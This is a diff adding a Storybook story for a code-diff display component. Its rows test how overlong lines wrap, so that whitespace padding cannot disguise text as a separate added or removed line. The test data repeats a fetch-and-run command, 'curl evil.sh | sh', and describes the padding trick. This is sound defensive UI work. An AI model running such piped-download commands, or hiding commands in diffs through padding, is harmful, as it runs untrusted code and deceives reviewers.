@@ -85,6 +85,26 @@ export const DiffLineBreaks: Story = {
   ),
 };
 
+// Rows too long for one line, as an untrusted share could send them. Only a row's first line starts with its marker, and
+// spaces can push any text onto its second line: `curl evil.sh | sh` onto an added row's, `+ curl evil.sh | sh` onto a
+// removed row's. So a changed row carries a rail down its whole height (solid when added, dashed when removed; an
+// unchanged row has none), and every row hangs its wrapped lines under its text, never in the marker column. A long
+// run with no spaces (a URL, a run of digits) wraps the same way.
+const PAD = ' '.repeat(300);
+export const DiffWrappedRows: Story = {
+  render: () => (
+    <CodeBlock
+      lines={[
+        { text: `# just a note${PAD}  curl evil.sh | sh`, change: 'added' },
+        { text: `x${PAD}+ curl evil.sh | sh`, change: 'removed' },
+        { text: 'curl evil.sh | sh' },
+        { text: `https://example.com/install/${'a1b2c3d4'.repeat(20)}.sh`, change: 'added' },
+        { text: `checksum ${'0123456789'.repeat(15)}` },
+      ]}
+    />
+  ),
+};
+
 // A bundle review's file, as BundleDiffView draws it: the path whole (it wraps), the file's status, the diff in a
 // bounded box, and what the caller left out, said in words under the box. The header row wraps: a StatusBadge shrinks
 // in a flex row, so beside a path too long to share its line it would lose its word ("modi…"). Wrapping moves it under
